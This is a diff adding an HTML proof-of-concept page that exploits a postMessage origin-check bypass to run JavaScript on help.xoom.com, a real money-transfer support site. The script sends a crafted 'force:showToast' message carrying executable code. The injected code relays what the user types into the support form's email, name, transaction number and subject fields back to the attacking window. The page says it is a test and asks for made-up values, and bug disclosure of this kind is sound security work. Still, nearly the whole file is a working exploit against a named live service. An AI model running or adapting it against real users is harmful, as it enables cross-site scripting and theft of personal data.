@@ -1,0 +1,86 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>PoC — postMessage origin check bypass on help.xoom.com</title>
+<style>
+ body{font:15px system-ui;margin:24px;max-width:900px}
+ #log{white-space:pre-wrap;border:1px solid #999;padding:10px;min-height:220px;font:13px ui-monospace,monospace}
+ .warn{background:#fff3cd;border:1px solid #e0c060;padding:10px;margin:10px 0}
+ .ok{color:#060}
+ .bad{color:#b00}
+ button{font-size:16px;padding:8px 16px}
+</style>
+<h3>Security test page · Xoom postMessage / DOM XSS PoC</h3>
+<p>This page: <b id="me"></b> <span id="dotnote"></span></p>
+<div class="warn">
+ <b>Type made-up values only. Never press Submit on the Xoom page.</b><br>
+ This page records nothing and sends nothing to any server. Everything stays in this tab.
+</div>
+<p><button id="b">Open Xoom support</button> &nbsp; <span id="status" class="bad"></span></p>
+<p id="fallback" style="display:none">Popup blocked? <a id="manual" href="https://help.xoom.com/s/contactsupport?language=en_US" target="xoomvictim" rel="opener">Open the Xoom page manually</a>, then press <b>Send message</b>.</p>
+<p><button id="send" style="display:none">Send message</button></p>
+<p>Received from the other window:</p>
+<div id="log"></div>
+<script>
+const TARGET = 'https://help.xoom.com/s/contactsupport?language=en_US';
+const XOOM = 'https://help.xoom.com';
+me.textContent = location.origin;
+const dotted = location.hostname.endsWith('.');
+dotnote.innerHTML = dotted
+  ? '<span class="ok">hostname ends with a dot — the bypass can fire here.</span>'
+  : '<span class="bad">hostname has no final dot — add one (https://' + location.hostname + './) or the Xoom page will ignore the messages.</span>';
+
+// Runs inside the Xoom window. Reads four named form fields only; posts them back to this page.
+function inXoom(home) {
+  if (window.__zzq) return;
+  window.__zzq = 1;
+  const fields = ['email', 'name', 'transactionNumber', 'subject'];
+  const send = (type, more) => window.opener.postMessage(Object.assign({ zzq: type }, more), home);
+  const find = root => {
+    const hit = root.querySelector('input[name="email"]');
+    if (hit) return hit;
+    for (const n of root.querySelectorAll('*')) {
+      const r = n.shadowRoot && find(n.shadowRoot);
+      if (r) return r;
+    }
+  };
+  const d = document.createElement('div');
+  d.textContent = 'XSS PoC: attacker JavaScript is running on ' + location.origin;
+  d.style.cssText = 'position:fixed;left:0;right:0;bottom:0;z-index:2147483647;background:#c00;color:#fff;font:bold 22px system-ui;padding:16px;text-align:center';
+  document.documentElement.appendChild(d);
+  send('running', { origin: location.origin, path: location.pathname });
+  const t = setInterval(() => { if (find(document)) { clearInterval(t); send('form-present', {}); } }, 500);
+  window.addEventListener('input', e => {
+    const el = e.composedPath()[0];
+    if (el && fields.includes(el.name)) send('typed', { field: el.name, value: el.value });
+  }, true);
+}
+
+let start = 0, timer = 0, win = null;
+const log = s => { document.getElementById('log').textContent += ((performance.now() - start) / 1000).toFixed(1) + 's  ' + s + '\n'; };
+const status = (s, bad) => { const e = document.getElementById('status'); e.textContent = s; e.className = bad ? 'bad' : 'ok'; };
+
+function attach(w, name) {
+  win = w || window.open('', name);
+  if (!win) { status('Popup blocked — use the manual link below.', true); fallback.style.display = 'block'; send.style.display = 'inline-block'; return; }
+  start = performance.now();
+  status('window opened', false);
+  const code = '((' + inXoom + ')(' + JSON.stringify(location.origin) + '),function(){return {label:"PoC"}})';
+  const msg = JSON.stringify({ event: 'force:showToast', arguments: {
+    title: 'PoC', mode: 'dismissible', type: 'info', message: 'PoC', messageTemplate: 'PoC {0}',
+    messageTemplateData: [{ exprType: 'FUNCTION', byValue: false, args: [], code }] } });
+  const push = () => { try { win.postMessage(msg, '*'); } catch (e) {} };
+  let n = 0;
+  timer = setInterval(() => { if (++n > 60) { clearInterval(timer); log('gave up after 60 attempts'); return; } push(); }, 1500);
+  push();
+}
+
+b.onclick = () => { attach(window.open(TARGET, 'xoomvictim'), 'xoomvictim'); };
+send.onclick = () => attach(null, 'xoomvictim');
+manual.onclick = () => { status('link opened — press Send message after the Xoom page loads', false); };
+
+addEventListener('message', e => {
+  if (e.origin !== XOOM || !e.data || !e.data.zzq) return;
+  if (e.data.zzq === 'running') { status('script is running on ' + XOOM, false); clearInterval(timer); }
+  log('from ' + e.origin + '  ' + JSON.stringify(e.data));
+});
+</script>
